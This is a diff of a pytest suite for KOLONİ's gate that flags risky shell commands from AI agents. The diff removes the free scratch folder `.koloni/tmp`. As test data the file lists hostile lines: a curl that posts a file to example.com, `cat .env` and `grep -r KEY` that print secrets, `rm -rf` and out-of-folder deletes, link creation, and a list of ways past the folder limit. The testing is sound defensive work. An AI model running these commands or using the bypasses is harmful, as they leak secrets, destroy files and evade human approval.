@@ -13,7 +13,7 @@ from pathlib import Path
 import pytest
 
 from app.llm.model_native import _unwrapped
-from app.shell import commands, scratch_delete
+from app.shell import command_facts, commands
 from app.shell.command_facts import STEERS
 from tests.fakes import Script, ScriptedExecutor
 from tests.test_agent_commands import cmd
@@ -351,9 +351,9 @@ def test_b198_one_that_opens_or_writes_it_still_asks(line):
     assert commands.danger(line)
 
 
-# K-koloni-klasor (live): a Codex Lead's headless Chrome with --user-data-dir=.koloni\browser-smoke
-# asked at Full auto. The agents' scratch is .koloni/tmp/: no card, any level.
-SCRATCH = [
+# k-tmp-sil: KOLONİ keeps no agents' scratch: `.koloni/tmp/` is `.koloni` as the rest is (it was
+# free from K-koloni-klasor to 0.2.1).
+WAS_SCRATCH = [
     "chrome --headless --user-data-dir=.koloni\\tmp\\browser-smoke",
     "echo x > .koloni/tmp/a.log",
     "Set-Content -Path:.KOLONI\\TMP\\x.txt y",
@@ -389,24 +389,14 @@ NOT_SCRATCH = [
 ]
 
 
-@pytest.mark.parametrize("line", SCRATCH)
-def test_the_scratch_under_koloni_tmp_is_no_standing_name(line):
-    assert not commands.names_koloni(line) and commands.names_standing(line) == ""
-    assert commands.danger(line) == ""
-
-
 @pytest.mark.parametrize("line", NOT_SCRATCH)
-def test_the_rest_of_koloni_still_asks_and_the_card_says_where_scratch_goes(line):
+def test_the_rest_of_koloni_still_asks(line):
     assert commands.danger(line)
-    if ".koloni/settings.json" in line:
-        assert commands.danger(line).endswith(
-            "Scratch belongs under .koloni/tmp/: put it there and run again."
-        )
 
 
-# (live) Work inside the scratch asked at every level: run_command's `cwd` there (`with_cwd`), or
-# the agent's own `cd` into it. One plain change of folder into it at the line's start is no climb.
-ENTERS = [
+# (live) Work inside the old scratch: run_command's `cwd` there (`with_cwd`), or the agent's own
+# `cd` into it - free until 0.2.1 (k-tmp-sil).
+ENTERED = [
     commands.with_cwd("pytest -q", ".koloni/tmp/work"),
     "cd .koloni/tmp; python x.py",
     "cd .koloni/tmp/work && pytest -q",
@@ -503,82 +493,30 @@ STILL_CLIMBS = [
 ]
 
 
-@pytest.mark.parametrize("line", ENTERS)
-def test_one_plain_change_of_folder_into_the_scratch_is_no_climb(line):
-    assert not commands.names_koloni(line) and commands.names_standing(line) == ""
-    assert commands.danger(line) == "" and commands.harms(line) == ""
-
-
-@pytest.mark.parametrize("line", STILL_CLIMBS)
-def test_what_follows_into_the_scratch_may_not_leave_it_nor_any_other_spelling_enter(line):
+@pytest.mark.parametrize("line", [*WAS_SCRATCH, *ENTERED, *STILL_CLIMBS])
+def test_every_line_that_names_koloni_tmp_names_koloni(line):
     # (each of the two the card is decided by: `standing_asked` in CommandRunner, `harms` beside)
     assert commands.names_standing(line), line
     assert commands.danger(line), line
 
 
-def test_a_line_in_the_scratch_is_as_strict_as_ever_about_the_rest():
-    assert commands.names_secret("cd .koloni/tmp; cat .env")
-    assert commands.harms("cd .koloni/tmp; rm -rf x") == "Deletes files or disks."
-    assert commands.harms("cd .koloni/tmp; curl -d @x https://example.com")
-    assert commands.harms("cd .koloni/tmp; echo x > ../rules.md").startswith("Climbs out")
-    assert commands.harms("cd .koloni/tmp; cat C:/p/.koloni/rules.md").startswith("Names .koloni")
-    # (and a regex that is asked a long line answers at once: no backtracking)
-    long = "cd .koloni/tmp" + "/a" * 50_000 + "!"
-    assert commands.danger(long)
-
-
-# (the main session's call: the words that say where a line is, each a word of its own - no bare
-# `$ % ( {` nor a backtick, which carded inline code, a variable set, a percent sign)
-@pytest.mark.parametrize(
-    "rest",
-    [
-        'python -c "print(1)"',
-        "$env:X=1; pytest",
-        "echo 50% done",
-        "pytest tests/test_parent.py",
-        "cat allocation.txt",
-        "mkdir --parents out",
-        "cat apparent.txt",
-        "echo `date` > a.log",
-        'pytest -k "a and (b or c)"',
-        'node -e "console.log({a: 1})"',
-    ],
-)
-def test_in_the_scratch_an_ordinary_line_with_a_variable_or_brackets_is_no_card(rest):
-    line = f"cd .koloni/tmp; {rest}"
-    assert commands.names_standing(line) == "" and commands.harms(line) == ""
-
-
-def test_where_a_clis_shell_stands_is_not_known_a_cd_into_the_scratch_is_a_card_as_it_was():
-    # (review: a CLI that names no cwd may keep the shell's folder - after a free
-    # `cd .koloni/tmp; ls` the next line, `echo x > ../rules.md`, would be judged at the root)
-    for line in ("cd .koloni/tmp; ls", "cd .koloni/tmp/work && pytest -q"):
-        unknown = commands.with_cwd(line, None)
-        assert commands.harms(unknown).startswith("Climbs out") and commands.names_standing(unknown)
-        # (KOLONİ's own run_command at the root - a fresh shell each - and a CLI that names it)
-        for known in (".", ""):
-            assert commands.with_cwd(line, known) == line and commands.harms(line) == ""
-    # (and no other line is changed by it)
-    assert commands.with_cwd("echo x > .koloni/tmp/a.log", None) == "echo x > .koloni/tmp/a.log"
-
-
 @pytest.mark.parametrize(
     "line",
     [
-        "cd .koloni\\tmp\\work; grep -r KEY .",
-        "sl .koloni/tmp; grep -r KEY .",
-        "cd .koloni/tmp/work; rg KEY",
-        "cd .koloni/tmp/work && grep -r KEY .",
+        "cd .koloni\\worktrees\\work; grep -r KEY .",
+        "sl .koloni/worktrees/work; grep -r KEY .",
+        "cd .koloni/worktrees/work; rg KEY",
+        "cd .koloni/worktrees/work && grep -r KEY .",
     ],
 )
-def test_a_search_after_a_cd_into_the_scratch_is_judged_where_the_line_began_too(line, tmp_path):
+def test_a_search_after_a_cd_into_a_tree_is_judged_where_the_line_began_too(line, tmp_path):
     # (review, measured: in sh the backslash path is no folder and `sl` no command - the `cd`
     # fails and the search runs in the project, printing its `.env`)
-    (tmp_path / ".koloni" / "tmp" / "work").mkdir(parents=True)
+    (tmp_path / ".koloni" / "worktrees" / "work").mkdir(parents=True)
     (tmp_path / ".env").write_text("KEY=1", encoding="utf-8")
     assert ".env" in commands.search_reason(line, tmp_path)
     # (run_command's own cwd there - no `cd` that can fail - is none)
-    assert commands.search_reason("grep -r KEY .", tmp_path, ".koloni/tmp/work") == ""
+    assert commands.search_reason("grep -r KEY .", tmp_path, ".koloni/worktrees/work") == ""
 
 
 def test_a_command_is_judged_with_its_cwd():
@@ -714,9 +652,8 @@ def rule_from_before(monkeypatch):
     monkeypatch.setattr("app.api.commands.tidy_rule", lambda prefix: prefix)
 
 
-# B-336 (live): a delete in the scratch had "Deletes files or disks." at Full auto. `danger` stays
-# strict - no rule is offered for a delete, nor covers one -; the card is left out where it is
-# decided (`scratch_delete_only`, `AgentRunner._harm_asks`).
+# B-336 (live): a delete in the old scratch ran with no card from B-336 to 0.2.1; since k-tmp-sil it
+# is a change of `.koloni`, never run (`command_facts.KOLONI_REACH`).
 SCRATCH_DELETES = [
     "Remove-Item .koloni/tmp/not.txt",
     "rm .koloni/tmp/x",
@@ -741,19 +678,14 @@ SCRATCH_DELETES = [
 
 
 @pytest.mark.parametrize("line", SCRATCH_DELETES)
-def test_a_delete_in_the_scratch_is_no_card_but_still_harm_with_no_rule_offered(line, tmp_path):
-    (tmp_path / ".koloni" / "tmp").mkdir(parents=True)
-    (tmp_path / ".koloni" / "tmp" / "a.png").write_text("x")
-    # (Off Windows `.koloni\tmp\a.log` is one file of that name beside .koloni: asked.)
-    windows_only = "\\" in line
-    assert scratch_delete.scratch_delete_only(line, str(tmp_path)) is (
-        sys.platform == "win32" or not windows_only
-    )
+def test_a_delete_in_koloni_tmp_is_the_koloni_limit_now(line):
+    # (Off Windows `.koloni\tmp\a.log` is one file of that name beside .koloni: asked as a delete.)
+    if sys.platform == "win32" or "\\" not in line:
+        assert command_facts.limit(line) == command_facts.KOLONI_REACH, line
     assert commands.harms(line) and commands.suggest_prefix(line) == ""
-    assert not scratch_delete.scratch_delete_only(line, None)  # (a copy's, a CLI's own: asked)
 
 
-# The review of B-336: each of these deleted, or wrote, outside the scratch with no card.
+# The review of B-336: each of these deleted, or wrote, outside the old scratch - harms all.
 OUTSIDE = "C:\\Users\\someone\\out.txt"
 BYPASSES = [
     f"Remove-Item .koloni/tmp/c,{OUTSIDE}",
@@ -852,96 +784,19 @@ BYPASSES = [
 
 
 @pytest.mark.parametrize("line", BYPASSES)
-def test_a_delete_that_may_leave_the_scratch_is_a_card_with_no_rule(line, tmp_path):
-    (tmp_path / ".koloni" / "tmp").mkdir(parents=True)
-    assert not scratch_delete.scratch_delete_only(line, str(tmp_path))
+def test_a_delete_that_may_leave_the_old_scratch_harms_with_no_rule(line):
     assert commands.harms(line) and commands.suggest_prefix(line) == ""
-
-
-def test_a_recursive_delete_of_a_path_too_long_to_look_into_is_a_card_not_an_error(
-    tmp_path, monkeypatch
-):
-    (tmp_path / ".koloni" / "tmp" / "out").mkdir(parents=True)
-    assert not scratch_delete.scratch_delete_only(
-        "rm -rf .koloni/tmp/" + "a" * 40_000, str(tmp_path)
-    )
-
-    def too_long(path):
-        raise ValueError("scandir: path too long for Windows")
-
-    monkeypatch.setattr(commands.os, "scandir", too_long)
-    assert not scratch_delete.scratch_delete_only("rm -rf .koloni/tmp/out", str(tmp_path))
 
 
 def test_the_links_looked_for_under_a_recursive_delete_are_counted_for_the_line(tmp_path):
     # (review: 10,000 entries for each path was no bound on a line of many)
     for name in ("a", "b"):
-        (tmp_path / ".koloni" / "tmp" / name).mkdir(parents=True)
+        (tmp_path / "out" / name).mkdir(parents=True)
         for n in range(3):
-            (tmp_path / ".koloni" / "tmp" / name / f"{n}.txt").write_text("x")
-    real = [os.path.realpath(tmp_path / ".koloni" / "tmp" / name) for name in ("a", "b")]
+            (tmp_path / "out" / name / f"{n}.txt").write_text("x")
+    real = [os.path.realpath(tmp_path / "out" / name) for name in ("a", "b")]
     assert not commands._holds_link(real) and not commands._holds_link(real, 6)
     assert commands._holds_link(real, 5) and not commands._holds_link(real[:1], 5)
-
-
-def test_a_link_in_the_scratch_is_a_card_to_make_and_one_to_delete_through(tmp_path):
-    for line in (
-        "New-Item -ItemType:Junction -Path .koloni/tmp/l -Target C:\\Users",
-        "ni -ItemType:SymbolicLink x -Target ..",
-    ):
-        assert commands.harms(line) == "Makes a link, which can point anywhere."
-    (tmp_path / ".koloni" / "tmp").mkdir(parents=True)
-    away = tmp_path / "away"
-    away.mkdir()
-    (away / "file").write_text("keep")
-    link = tmp_path / ".koloni" / "tmp" / "l"
-    if os.name == "nt":
-        import _winapi
-
-        _winapi.CreateJunction(str(away), str(link))
-    else:
-        os.symlink(away, link)
-    for line in (
-        "Remove-Item .koloni/tmp/l/file",
-        "rm .koloni/tmp/l",
-        "rm .koloni/tmp/*/file",
-        "rm -rf .koloni/tmp/l",
-        "Remove-Item -Recurse -Force .koloni/tmp/l/",
-    ):
-        assert not scratch_delete.scratch_delete_only(line, str(tmp_path)), line
-    # (a recursive delete of a folder with a link anywhere below it: Windows PowerShell's
-    # deletes through a junction)
-    deep = tmp_path / ".koloni" / "tmp" / "out" / "a"
-    deep.mkdir(parents=True)
-    (deep / "kept.txt").write_text("x")
-    assert scratch_delete.scratch_delete_only("rm -rf .koloni/tmp/out", str(tmp_path))
-    if os.name == "nt":
-        _winapi.CreateJunction(str(away), str(deep / "j"))
-    else:
-        os.symlink(away, deep / "j")
-    for line in ("rm -rf .koloni/tmp/out", "Remove-Item -Recurse -Force .koloni/tmp/out/a"):
-        assert not scratch_delete.scratch_delete_only(line, str(tmp_path)), line
-    assert scratch_delete.scratch_delete_only("rm .koloni/tmp/out/a/kept.txt", str(tmp_path))
-    os.rmdir(deep / "j") if os.name == "nt" else os.unlink(deep / "j")
-    # (a dot-folder junction a wildcard of PowerShell's would find: no wildcard is card-free)
-    dotted = tmp_path / ".koloni" / "tmp" / ".j"
-    if os.name == "nt":
-        _winapi.CreateJunction(str(away), str(dotted))
-    else:
-        os.symlink(away, dotted)
-    for line in ("Remove-Item -Force .koloni/tmp/*/file", "Remove-Item .koloni/tmp/.j/file"):
-        assert not scratch_delete.scratch_delete_only(line, str(tmp_path)), line
-    os.rmdir(dotted) if os.name == "nt" else os.unlink(dotted)
-    # (and a scratch that is itself a link is none of the project's)
-    os.rmdir(link) if os.name == "nt" else os.unlink(link)
-    other = tmp_path / "other"
-    (other / ".koloni").mkdir(parents=True)
-    if os.name == "nt":
-        _winapi.CreateJunction(str(away), str(other / ".koloni" / "tmp"))
-    else:
-        os.symlink(away, other / ".koloni" / "tmp")
-    assert not scratch_delete.scratch_delete_only("rm .koloni/tmp/file", str(other))
-    assert (away / "file").read_text() == "keep"
 
 
 def test_a_write_that_climbs_out_of_the_scratch_by_a_quoted_dot_names_koloni():
@@ -957,41 +812,19 @@ def test_a_write_that_climbs_out_of_the_scratch_by_a_quoted_dot_names_koloni():
         assert commands.harms(line), line
 
 
-def test_a_project_folder_with_a_bracket_in_its_name_is_read_as_a_name(tmp_path):
-    # (its second review: `[` in the root made a glob of it, which found nothing and passed)
-    root = tmp_path / "a[b]"
-    (root / ".koloni" / "tmp").mkdir(parents=True)
-    assert scratch_delete.scratch_delete_only("rm .koloni/tmp/x", str(root))
-    assert not scratch_delete.scratch_delete_only("rm .koloni/tmp/*", str(root))
-
-
-# B-339 (live): what climbs out of the scratch said "Names .koloni"; a link said so too.
-def test_a_climb_out_of_the_scratch_says_so_and_a_link_is_a_link_first():
-    climb = commands.harms("cd .koloni/tmp; echo x > ../settings.json")
-    assert climb.startswith("Climbs out of .koloni/tmp")
+# B-339 (live): what climbs out of a free folder said "Names .koloni"; a link said so too. (Since
+# k-tmp-sil the free folders are KOLONİ's trees alone: `.koloni/tmp` is `.koloni`.)
+def test_a_climb_out_of_a_tree_says_so_and_a_link_is_a_link_first():
+    climb = commands.harms("cd .koloni/worktrees/x; cat ../../settings.json")
+    assert climb.startswith("Climbs out of KOLONİ's .koloni/worktrees/")
+    assert commands.harms("cd .koloni/tmp; echo x > ../settings.json").startswith("Names .koloni")
     assert commands.harms("echo x > .koloni/settings.json").startswith("Names .koloni")
     for line in ("cmd /c mklink /J .koloni\\tmp\\x ..", "mklink /J .koloni\\tmp\\x .."):
         assert commands.harms(line) == "Makes a link, which can point anywhere."
 
 
-# (live, 14 Nov 2026) `ls -la .koloni/tmp 2>&1; git status --short` asked: any git on the line
-# made the scratch `.koloni`. A git that only reads (`only_reads`' own list) beside it is free.
-@pytest.mark.parametrize(
-    "line",
-    [
-        "ls -la .koloni/tmp 2>&1; git status --short",
-        "git diff --stat; cat .koloni/tmp/a.log",
-        "python x.py > .koloni/tmp/out.log && git log -1",
-        "git status > .koloni/tmp/status.txt",
-        "git show HEAD:a.py > .koloni/tmp/a.py",
-        "git diff -- .koloni/tmp/a.log",
-    ],
-)
-def test_a_git_that_only_reads_beside_a_scratch_path_is_no_card(line):
-    assert not commands.names_koloni(line) and commands.names_standing(line) == ""
-    assert commands.harms(line) == ""
-
-
+# (live, 14 Nov 2026) `ls -la .koloni/tmp 2>&1; git status --short` asked; free beside a git that only
+# reads from then to 0.2.1. Since k-tmp-sil `.koloni/tmp` is `.koloni`, any git beside it or not.
 @pytest.mark.parametrize(
     "line",
     [
@@ -1012,7 +845,13 @@ def test_a_git_that_only_reads_beside_a_scratch_path_is_no_card(line):
         "git commit -m x .koloni/tmp/a",
         "git show HEAD:.koloni/rules.md > .koloni/tmp/r.md",
         "git branch x; ls .koloni/tmp",  # (a branch made: `git branch` alone only lists)
+        "ls -la .koloni/tmp 2>&1; git status --short",
+        "git diff --stat; cat .koloni/tmp/a.log",
+        "python x.py > .koloni/tmp/out.log && git log -1",
+        "git status > .koloni/tmp/status.txt",
+        "git show HEAD:a.py > .koloni/tmp/a.py",
+        "git diff -- .koloni/tmp/a.log",
     ],
 )
-def test_any_other_git_beside_a_scratch_path_still_asks(line):
+def test_any_git_beside_a_koloni_tmp_path_asks(line):
     assert commands.danger(line), line
